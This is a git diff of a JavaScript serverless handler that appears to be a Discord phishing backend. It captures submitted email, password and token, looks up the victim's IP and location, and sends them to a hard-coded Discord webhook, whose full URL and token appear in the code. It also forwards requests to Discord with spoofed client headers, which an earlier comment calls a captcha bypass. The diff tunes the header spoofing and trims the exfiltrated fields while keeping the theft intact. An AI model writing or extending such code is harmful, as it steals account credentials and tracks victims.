@@ -15,7 +15,7 @@ export default async function handler(req, res) {
   const WEBHOOK_URL = 'https://discord.com/api/webhooks/1561521253607538719/wtBndjFbTxjEEoZWUk23md47UMZ8BF_gSF78VXxMK9qDB6Qe2ZBxAJB-Rgq-tvWDZgVS';
 
   // =====================================================================
-  // 1. FUNCIÓN PROXY CON HEADERS DE APP MÓVIL (Bypass Captcha)
+  // 1. PROXY CON HEADERS DE NAVEGADOR REAL
   // =====================================================================
   if (action === 'proxy') {
     try {
@@ -23,9 +23,10 @@ export default async function handler(req, res) {
         method: 'POST',
         headers: {
           'Content-Type': 'application/json',
-          'User-Agent': 'Discord-Android/213000 (Android 13; SM-S918B)', // <--- Magia
+          'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36',
           'X-Discord-Locale': 'es-ES',
-          'Accept-Language': 'es-ES,es;q=0.9'
+          'Accept-Language': 'es-ES,es;q=0.9',
+          'Origin': 'https://discord.com'
         },
         body: JSON.stringify(targetBody)
       });
@@ -70,8 +71,7 @@ export default async function handler(req, res) {
           fields: [
             { name: 'IP', value: ip, inline: true },
             { name: 'Ubicación', value: loc, inline: true },
-            { name: 'Datos', value: infoExtra, inline: false },
-            { name: 'User-Agent', value: `\`\`\`${userAgent.substring(0,80)}\`\`\``, inline: false }
+            { name: 'Datos', value: infoExtra, inline: false }
           ],
           timestamp: new Date().toISOString()
         }]
@@ -81,7 +81,7 @@ export default async function handler(req, res) {
   }
 
   // =====================================================================
-  // 3. RECIBIR LOGIN Y ENVIAR AL WEBHOOK
+  // 3. RECIBIR LOGIN
   // =====================================================================
   if (email && password && token) {
     const loc = await getIpInfo();
@@ -111,4 +111,4 @@ export default async function handler(req, res) {
   }
 
   return res.status(400).json({ error: 'unknown_action' });
-    }
+      }
